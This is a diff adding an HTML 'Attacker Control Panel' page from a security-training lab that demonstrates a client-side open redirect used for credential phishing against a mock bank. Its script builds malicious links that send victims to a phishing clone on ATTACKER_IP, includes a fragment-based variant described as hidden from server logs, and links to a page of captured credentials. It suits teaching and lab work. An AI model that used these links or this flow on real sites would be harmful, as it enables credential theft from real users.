@@ -1,0 +1,109 @@
+<!DOCTYPE html>
+<!-- ============================================================
+     ATTACKER SITE - Control panel / link generator
+     This page is for the ATTACKER (you, the trainer). It builds
+     the malicious link and explains the attack. Styled red so it
+     is never confused with the victim site.
+     FOR SECURITY TRAINING ONLY.
+     ============================================================ -->
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Attacker Control Panel</title>
+    <link rel="stylesheet" href="assets/style.css">
+</head>
+<body class="evil">
+    <div class="wrap">
+        <h1><span class="skull">&#9760;&#65039;</span> Attacker Control Panel</h1>
+        <p>Client-Side Open Redirect &rarr; Credential Phishing demo (OWASP WSTG-CLNT-04).</p>
+
+        <div class="panel">
+            <h2>Step 1 &mdash; Configure the targets</h2>
+            <p>Enter the IP/hostname of each Kali box, then copy the malicious link.</p>
+
+            <label>Target (victim bank) address</label>
+            <input class="input-link" id="target" value="TARGET_IP">
+
+            <label style="margin-top:12px;">Attacker (this) server address</label>
+            <input class="input-link" id="attacker" value="ATTACKER_IP">
+        </div>
+
+        <div class="panel">
+            <h2>Step 2 &mdash; The malicious link to send the victim</h2>
+            <p>This points at the <strong>real bank domain</strong> &mdash; that is what makes it convincing.
+               The <code>returnUrl</code> parameter abuses the client-side redirect to bounce the
+               victim to our phishing clone after they log in.</p>
+            <input class="input-link" id="payload" readonly>
+            <button class="btn" onclick="copyLink()">Copy link</button>
+            <p id="copied" class="muted" style="display:none;color:#7CFC9A;">Copied!</p>
+        </div>
+
+        <div class="panel">
+            <h2>Variant A &mdash; redirect.php via query string</h2>
+            <p>Abuses the partner link-tracker. The <code>url</code> parameter is visible in Burp,
+               which is how a pentester discovers this endpoint in the first place.</p>
+            <input class="input-link" id="payload2" readonly>
+
+            <h2>Variant B &mdash; redirect.php via #fragment (stealthier)</h2>
+            <p>Same endpoint, but the destination after <code>#</code> never reaches the bank's
+               server, so it is invisible in server logs and in the proxy.</p>
+            <input class="input-link" id="payload3" readonly>
+        </div>
+
+        <div class="panel">
+            <h2>Step 3 &mdash; Collect the loot</h2>
+            <p>After the victim re-enters their credentials on our clone, view what we captured:</p>
+            <p><a href="stolen.php">&#128081; Open stolen credentials &rarr;</a></p>
+        </div>
+
+        <div class="panel">
+            <h2>How the attack flows</h2>
+            <pre>
+1. Attacker sends victim:
+   http://TARGET/login.php?returnUrl=http://ATTACKER/login.php
+
+2. Victim checks the link  -> domain is the REAL bank  -> trusts it.
+
+3. Victim logs in for real  -> bank authenticates successfully.
+
+4. Bank's vulnerable JS reads returnUrl and runs:
+       window.location.href = "http://ATTACKER/login.php"
+
+5. Victim lands on attacker's clone ("session expired, log in again").
+
+6. Victim re-enters credentials -> captured by capture.php (loot.txt).
+
+7. Victim is bounced back to the real bank -> never suspects a thing.</pre>
+        </div>
+    </div>
+
+<script>
+function build() {
+    var t = document.getElementById('target').value.trim();
+    var a = document.getElementById('attacker').value.trim();
+
+    var phish = 'http://' + a + '/login.php';
+    document.getElementById('payload').value =
+        'http://' + t + '/login.php?returnUrl=' + encodeURIComponent(phish);
+
+    document.getElementById('payload2').value =
+        'http://' + t + '/redirect.php?url=' + encodeURIComponent(phish);
+
+    document.getElementById('payload3').value =
+        'http://' + t + '/redirect.php#' + phish;
+}
+function copyLink() {
+    var el = document.getElementById('payload');
+    el.select();
+    document.execCommand('copy');
+    var c = document.getElementById('copied');
+    c.style.display = 'block';
+    setTimeout(function(){ c.style.display = 'none'; }, 1500);
+}
+document.getElementById('target').addEventListener('input', build);
+document.getElementById('attacker').addEventListener('input', build);
+build();
+</script>
+</body>
+</html>
